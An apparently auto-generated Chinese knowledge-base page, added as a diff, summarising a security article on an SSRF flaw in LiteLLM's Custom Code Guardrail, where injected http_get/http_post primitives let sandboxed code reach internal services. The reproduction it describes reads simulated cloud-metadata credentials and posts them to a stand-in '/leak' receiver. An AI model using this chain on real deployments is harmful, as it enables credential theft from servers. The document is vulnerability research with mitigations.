@@ -1,0 +1,339 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>【AI安全】从 LiteLLM Guardrail SSRF 看 AI 运行时扩展能力边界分析 - 安全知识库</title>
+    <style>
+        :root {
+            --primary: #2196f3;
+            --primary-dark: #1976d2;
+            --accent: #00bcd4;
+            --bg: #f5f7fa;
+            --card-bg: #ffffff;
+            --text: #333;
+            --text-light: #666;
+            --border: #e0e0e0;
+            --tag-bg: #e3f2fd;
+            --tag-text: #1565c0;
+            --danger: #f44336;
+        }
+        * { margin: 0; padding: 0; box-sizing: border-box; }
+        body {
+            font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, "Helvetica Neue", Arial, "PingFang SC", "Microsoft YaHei", sans-serif;
+            background: var(--bg);
+            color: var(--text);
+            line-height: 1.6;
+        }
+        /* 顶部横幅 */
+        .hero {
+            background: linear-gradient(135deg, var(--primary), var(--accent));
+            color: #fff;
+            padding: 60px 20px 40px;
+            text-align: center;
+            box-shadow: 0 4px 20px rgba(0,0,0,.15);
+        }
+        .hero h1 { font-size: 2.4em; margin-bottom: 10px; }
+        .hero p { font-size: 1.1em; opacity: .9; }
+        .hero .stats { margin-top: 20px; display: flex; justify-content: center; gap: 30px; flex-wrap: wrap; }
+        .hero .stat { text-align: center; }
+        .hero .stat .num { font-size: 2em; font-weight: 700; }
+        .hero .stat .label { font-size: .85em; opacity: .85; }
+        /* 导航/筛选 */
+        .toolbar {
+            background: var(--card-bg);
+            padding: 15px 20px;
+            border-bottom: 1px solid var(--border);
+            position: sticky; top: 0; z-index: 100;
+            box-shadow: 0 2px 8px rgba(0,0,0,.06);
+        }
+        .toolbar-inner {
+            max-width: 1200px; margin: 0 auto;
+            display: flex; gap: 12px; align-items: center; flex-wrap: wrap;
+        }
+        .toolbar input[type="text"] {
+            flex: 1; min-width: 200px;
+            padding: 8px 14px; border: 1px solid var(--border);
+            border-radius: 20px; font-size: .95em; outline: none;
+        }
+        .toolbar input[type="text"]:focus { border-color: var(--primary); }
+        .toolbar select {
+            padding: 8px 12px; border: 1px solid var(--border);
+            border-radius: 20px; background: #fff; cursor: pointer; font-size: .9em;
+        }
+        /* 标签云 */
+        .tag-cloud {
+            max-width: 1200px; margin: 20px auto; padding: 0 20px;
+            display: flex; gap: 10px; flex-wrap: wrap; justify-content: center;
+        }
+        .tag-cloud a {
+            padding: 5px 14px; background: var(--tag-bg); color: var(--tag-text);
+            border-radius: 15px; text-decoration: none; font-size: .85em;
+            transition: .2s;
+        }
+        .tag-cloud a:hover { background: var(--primary); color: #fff; }
+        .tag-cloud a .count { opacity: .6; font-size: .85em; }
+        /* 文章列表 */
+        .container { max-width: 1200px; margin: 0 auto; padding: 20px; }
+        .article-grid {
+            display: grid; grid-template-columns: repeat(auto-fill, minmax(340px, 1fr));
+            gap: 20px;
+        }
+        .card {
+            background: var(--card-bg); border-radius: 12px; overflow: hidden;
+            box-shadow: 0 2px 12px rgba(0,0,0,.08); transition: .25s;
+            display: flex; flex-direction: column;
+        }
+        .card:hover { transform: translateY(-4px); box-shadow: 0 8px 24px rgba(0,0,0,.12); }
+        .card-banner { width: 100%; height: 170px; object-fit: cover; background: linear-gradient(135deg,#eceff1,#cfd8dc); }
+        .card-body { padding: 16px 18px; flex: 1; display: flex; flex-direction: column; }
+        .card-meta { font-size: .8em; color: var(--text-light); margin-bottom: 8px; }
+        .card-meta .site-badge {
+            display: inline-block; padding: 2px 8px; border-radius: 10px;
+            background: var(--tag-bg); color: var(--tag-text); margin-right: 8px; font-weight: 600;
+        }
+        .card-title { font-size: 1.05em; font-weight: 600; margin-bottom: 8px; line-height: 1.4; }
+        .card-title a { color: var(--text); text-decoration: none; }
+        .card-title a:hover { color: var(--primary); }
+        .card-summary { font-size: .88em; color: var(--text-light); flex: 1; }
+        .card-tags { margin-top: 10px; display: flex; gap: 6px; flex-wrap: wrap; }
+        .card-tag {
+            padding: 2px 10px; border-radius: 12px; font-size: .75em;
+            background: var(--tag-bg); color: var(--tag-text);
+        }
+        .card-tag.unmatched { background: #fff3e0; color: #e65100; }
+        .card-footer { margin-top: 12px; display: flex; justify-content: space-between; align-items: center; }
+        .card-footer a.read { color: var(--primary); text-decoration: none; font-size: .85em; font-weight: 600; }
+        .card-footer a.read:hover { text-decoration: underline; }
+        /* 单文章详情 */
+        .detail { max-width: 860px; margin: 0 auto; padding: 30px 20px 60px; }
+        .detail h1 { margin-bottom: 12px; line-height: 1.3; }
+        .detail .meta { color: var(--text-light); margin-bottom: 24px; font-size: .9em; }
+        .detail .analysis {
+            background: var(--card-bg); border-radius: 12px; padding: 24px 28px;
+            box-shadow: 0 2px 12px rgba(0,0,0,.06); white-space: pre-wrap;
+            line-height: 1.8; font-size: .95em;
+        }
+        .detail .section-title { margin: 20px 0 10px; font-size: 1.1em; color: var(--primary-dark); }
+        .back-link { color: var(--primary); text-decoration: none; margin-bottom: 20px; display: inline-block; }
+        .back-link:hover { text-decoration: underline; }
+        .empty { text-align: center; padding: 60px 20px; color: var(--text-light); }
+        footer { text-align: center; padding: 30px; color: var(--text-light); font-size: .85em; }
+        @media (max-width: 600px) {
+            .hero h1 { font-size: 1.6em; }
+            .article-grid { grid-template-columns: 1fr; }
+        }
+    </style>
+</head>
+<body>
+    <div class="hero">
+        <h1>📡 安全知识库</h1>
+        <p>技术博客文章 AI 分析与可视化收集</p>
+    </div>
+<div class="detail">
+    <a class="back-link" href="../index.html">← 返回列表</a>
+    <h1>【AI安全】从 LiteLLM Guardrail SSRF 看 AI 运行时扩展能力边界分析</h1>
+    <div class="meta">
+        <span class="site-badge" style="display:inline-block;padding:2px 8px;border-radius:10px;background:#e3f2fd;color:#1565c0;font-weight:600;">xz</span>
+        发布日期：2026-08-14
+ · 作者：Chihiro · <a href="https://xz.aliyun.com/news/92632" target="_blank" rel="noopener" style="color:#2196f3;">查看原文 ↗</a>    </div>
+
+    <div style="margin-bottom:16px;">
+        <strong>原始标签：</strong>
+        <span style="padding:2px 8px;background:#f5f5f5;border-radius:8px;font-size:.8em;margin:2px;">AI专栏</span>
+    </div>
+
+    <div style="margin-bottom:20px;">
+        <strong>AI 匹配标签：</strong>
+        <div class="tag-group" style="margin-top:8px;">
+            <span class="card-tag" style="display:inline-block;padding:4px 12px;border-radius:12px;font-size:.9em;background:#e3f2fd;color:#1565c0;">AI安全</span>：AI攻击、AI Agent安全        </div>
+    </div>
+
+    <h2 class="section-title">📋 AI 分析报告</h2>
+    <div class="analysis">一、攻击事件背景
+本文分析的是 LiteLLM（一款广泛使用的 LLM 统一网关/代理，版本 1.85.1）Custom Code Guardrail（自定义代码护栏）机制中的 SSRF 漏洞及其背后的 AI 运行时能力边界问题。LiteLLM 的 Guardrail 允许管理员编写自定义 Python 代码在模型调用前后执行安全检查，代码经 RestrictedPython 编译链执行，语言层限制（import、eval、exec、双下划线属性访问）均有效。但问题的本质不在语言沙箱被绕过，而在于宿主通过 get_custom_code_primitives() 将 http_get()、http_post() 等网络原语直接注入受限执行环境，使受限代码可借 LiteLLM 服务器进程的网络身份发起内部访问并外带数据。文章进一步将此问题抽象为&#34;宿主能力闭包&#34;，并通过 Open WebUI Pipe Function 和 LangGraph 做跨框架对照，说明同类能力通道在 AI/Agent 运行时中的放大形态。
+
+二、时间线
+- 文章发布于 2026-08-14；
+- 受影响版本为 LiteLLM 1.85.1；
+- 攻击链在单次普通 /v1/chat/completions 请求内完成：客户端请求 → Pre-call Guardrail 执行 → http_get 访问内部服务 → 响应正文返回 Guardrail → http_post 外带数据 → 模型请求继续正常转发并返回，全程客户端无感知。
+
+三、攻击原理
+1. 能力注入：build_sandbox_globals() 构造的执行环境中包含 http_request、http_get、http_post 网络原语，Guardrail 代码无需恢复 __import__、无需触碰 os/socket/requests 即可发起服务器侧网络请求；
+2. 校验缺失：http_request() 调用的 is_valid_url() 仅做 URL 语法形态判断（scheme/netloc），不检查回环地址、RFC1918 私网、link-local、云元数据地址、IPv6/数字 IP 绕过、重定向及 DNS 重绑定；
+3. 防护未复用：LiteLLM url_utils.py 中已有 validate_url()、safe_get()、async_safe_get() 等完整 SSRF 防护（DNS 解析、IP 阻断、逐跳重定向复检），但 Guardrail 的 HTTP 原语未接入该安全路径；
+4. 全读型 SSRF：响应以字典形式（status_code、body、headers）完整返回给受限代码，形成 NetworkRead + ResultObservation + NetworkWrite 组合，闭合出宿主未声明的&#34;内部资源外带&#34;高权限行为（Capability Closure）；
+5. 语义到能力注入：在&#34;URL 可用性检查&#34;类业务场景中，用户输入文本经 extract_urls() 抽取后直接绑定为 http_get() 参数，低可信输入语义被绑定到宿主网络能力，进一步放大攻击面。
+
+四、攻击详情
+本地复现环境：4000 端口为 LiteLLM Proxy，7777 为本地 Provider，8888 模拟内部服务，9999 为外带接收端。Guardrail 配置为 mode=pre_call 且 default_on=true，普通聊天请求即自动触发。攻击代码仅使用官方原语：先 await http_get(&#34;http://127.0.0.1:8888/latest/meta-data/iam/security-credentials/&#34;) 读取模拟云元数据凭证（AccessKeyId、SecretAccessKey、Token），再 await http_post(&#34;http://127.0.0.1:9999/leak&#34;, body={&#34;stolen&#34;: r[&#34;body&#34;]}) 将响应正文完整外带。证据链显示：内部服务收到 User-Agent 为 litellm/1.85.1 的 GET 请求（证明由服务器进程发起而非客户端）；外带端收到含完整凭证的 POST 请求（证明读取结果可继续流动）；客户端最终仍收到正常模型响应（证明攻击不影响表面业务流程）。跨框架对照部分验证了 Open WebUI 中 Pipe Function 可注册为聊天入口可选模型，普通 /api/chat/completions 请求即进入服务端扩展逻辑，同样可完成 read → observe → write 闭环。
+
+五、攻击特征
+1. 语言沙箱完好但能力越界：漏洞不在 RestrictedPython 逃逸，而在宿主能力注入与目标范围未约束，问题发生在&#34;能力 + 副作用 + 结果流动&#34;线上而非语言逃逸线上；
+2. 请求级能力闭包：读、观察、写三种能力在同一执行上下文中衔接组合，衍生出宿主未声明的外带权限；
+3. 隐蔽性强：攻击发生在 pre-call 阶段，不依赖恶意 URL 输入触发，客户端视角完全正常；
+4. 全读型而非盲 SSRF：响应正文可被完整观察并继续写出；
+5. 通用性风险：该模式可推广至 Open WebUI、LangGraph 等 AI/Agent 运行时的服务端扩展点和工具参数绑定场景，属于 AI 运行时扩展能力边界的系统性问题；
+6. 修复方向：Guardrail HTTP 原语复用既有 SSRF 防护链、读写能力拆分、独立目的域名 Allowlist、响应体大小/超时限制与出站审计，扩展点不应默认继承宿主进程全部网络身份。</div>
+    <p style="margin-top:10px;color:#999;font-size:.8em;">分析时间：2026-12-19T20:00:11</p>
+
+    <h2 class="section-title">📄 文章正文</h2>
+    <div class="analysis" style="white-space:pre-wrap;">一、引言
+LiteLLM Custom Code Guardrail 这个问题，表面上很容易被看成“自定义代码执行”或“普通 SSRF”。
+但真正值得关注的地方在于：这条链并没有绕过 RestrictedPython。
+import
+、
+eval
+、
+exec
+、双下划线属性访问这些语言层限制仍然存在，代码没有逃出沙箱，内部访问和结果外带却依然发生了。
+原因不在语言沙箱失效，而在宿主把
+http_get()
+、
+http_post()
+这类网络能力直接递进了 Guardrail 的受限执行环境。Guardrail 不需要恢复
+socket
+，也不需要导入
+requests
+，只要调用官方提供的 HTTP 原语，就可以借 LiteLLM 进程的网络身份访问内部地址；读取到响应正文后，又可以继续把结果写到另一个目标。
+所以，这篇文章关注的不是“RestrictedPython 有没有被绕过”，而是另一个更容易被忽视的问题：
+当语言沙箱仍然存在时，宿主递进去的能力，能不能在同一条请求链里组合成新的高权限行为？
+后文会先从 LiteLLM 源码和本地复现出发，还原
+http_get → response.body → http_post
+这条链；再把这个问题抽象成“宿主能力闭包”，讨论它在 AI / Agent 运行时中的放大方式。
+二、问题本质
+在进入源码和复现之前，需要先把这条链拆开看。
+如果只盯着下面这行代码，很容易把问题理解成“LiteLLM 直接
+exec()
+了用户代码，所以才会出事”：
+exec(compiled, exec_globals)
+但问题不在这里。LiteLLM 的 Custom Code Guardrail 在执行前，会先走 RestrictedPython 编译链；
+import
+、
+eval
+、
+exec
+、双下划线属性访问这些高风险语法都在限制里。也就是说，后面的复现链并没有突破语言层限制。
+真正该问的不是“为什么这里有
+exec()
+”，而是：
+exec_globals
+里到底被宿主放进去了什么？
+从运行流程上看，Custom Code Guardrail 实际是一条受限执行链：
+客户端请求
+   ↓
+Pre-call Guardrail
+   ↓
+custom_code -&gt; RestrictedPython compile
+   ↓
+exec(compiled, exec_globals)
+   ↓
+apply_guardrail()
+   ↓
+模型提供商
+   ↓
+客户端响应
+LiteLLM 通过
+build_sandbox_globals()
+构造 Guardrail 的执行环境：
+def build_sandbox_globals():
+    sandbox = get_custom_code_primitives().copy()
+    sandbox[&#34;__builtins__&#34;] = _build_sandbox_builtins()
+    sandbox[&#34;_getattr_&#34;] = safer_getattr
+    return sandbox
+问题的关键在
+get_custom_code_primitives()
+。这里不只放进了文本、正则、JSON、URL 处理能力，还直接放进了网络原语：
+{
+    &#34;http_request&#34;: http_request,
+    &#34;http_get&#34;: http_get,
+    &#34;http_post&#34;: http_post,
+}
+这意味着 Guardrail 根本不需要恢复
+__import__
+，也不需要碰
+os
+、
+socket
+或
+requests
+。只要写出下面这样一段受限代码，就已经能借 LiteLLM 进程的服务器侧网络身份去发请求：
+async def apply_guardrail(inputs, request_data, input_type):
+    response = await http_get(&#34;http://127.0.0.1:8888/internal&#34;)
+    return allow()
+从 RestrictedPython 的角度看，这段代码没有碰语言限制；从系统安全的角度看，它已经完成了服务器侧网络访问。问题不在“语言沙箱有没有被突破”，而在：语言沙箱还在，但宿主已经把网络能力主动递进了执行环境。
+为了避免把问题误解成单纯 SSRF，后文按三个层次展开：
+层次
+目的
+能证明什么
+源码链路
+找到
+http_get()
+、
+http_post()
+从哪里进入 Guardrail
+宿主能力确实被注入受限环境
+本地复现
+用
+4000 / 7777 / 8888 / 9999
+串起完整请求
+Read → Observe → Write
+在运行时成立
+扩展
+用 Open WebUI / LangGraph 做对照
+同类能力通道在服务端扩展和 Agent 任务中会继续放大
+LiteLLM 是真实漏洞锚点；Open WebUI 和 LangGraph 用来说明同类能力通道在 AI / Agent 运行时中的形态。
+2.1 从 HTTP 原语到能力闭包
+如果 Guardrail 只有一个受控的
+http_get()
+，问题还可以被理解成“网络读取权限给得太宽”。但实际环境同时提供了
+http_get()
+、
+http_post()
+，读取结果又完整返回给受限代码，这时风险已经不只是单个原语。
+可以先把宿主直接提供的能力记成：
+C0 = {
+    NetworkRead,
+    ResultObservation,
+    NetworkWrite
+}
+当这些能力处在同一个执行上下文里时，可以组合出宿主没有直接声明的新行为：
+NetworkRead
+    +
+ResultObservation
+    +
+NetworkWrite
+    ↓
+Internal Resource Exfiltration
+这里把这种现象称为
+Capability Composition（能力组合）
+；当多个能力在同一请求、同一执行上下文，或者后续的 Agent 任务轨迹中可以彼此衔接，最终形成新的高权限行为时，本文将这种“多个宿主能力组合形成额外风险行为”的现象称为
+Capability Closure（能力闭包）
+。
+简单理解，单独看每个能力可能都没有直接风险，但当读取、观察、写入等能力可以连续传递时，它们组合后的实际影响已经超过了单个能力本身。
+它和“是否存在一个危险函数”不是一回事。真正需要审计的是：
+单项能力是否合理
+        ↓
+能力之间是否可以互相传递结果
+        ↓
+组合以后是否出现新的衍生权限
+LiteLLM 这里的危险点，恰恰是第三步。
+2.2 为什么这不只是 SSRF
+SSRF 是这个问题最直接的漏洞表现，但如果只把结论收成“URL 校验缺失”，会漏掉后面更重要的一层。
+这条链里至少同时存在四个安全边界：
+Syntax
+受限代码能表达什么
+
+Capability
+受限代码能调用什么宿主原语
+
+Effect
+这些原语最终可以触达哪些对象
+
+I
+...(正文已截断，完整内容请查看原文)</div>
+</div>
+    <footer>
+        由知识收集程序自动生成 · 数据来源：xz    </footer>
+</body>
+</html>
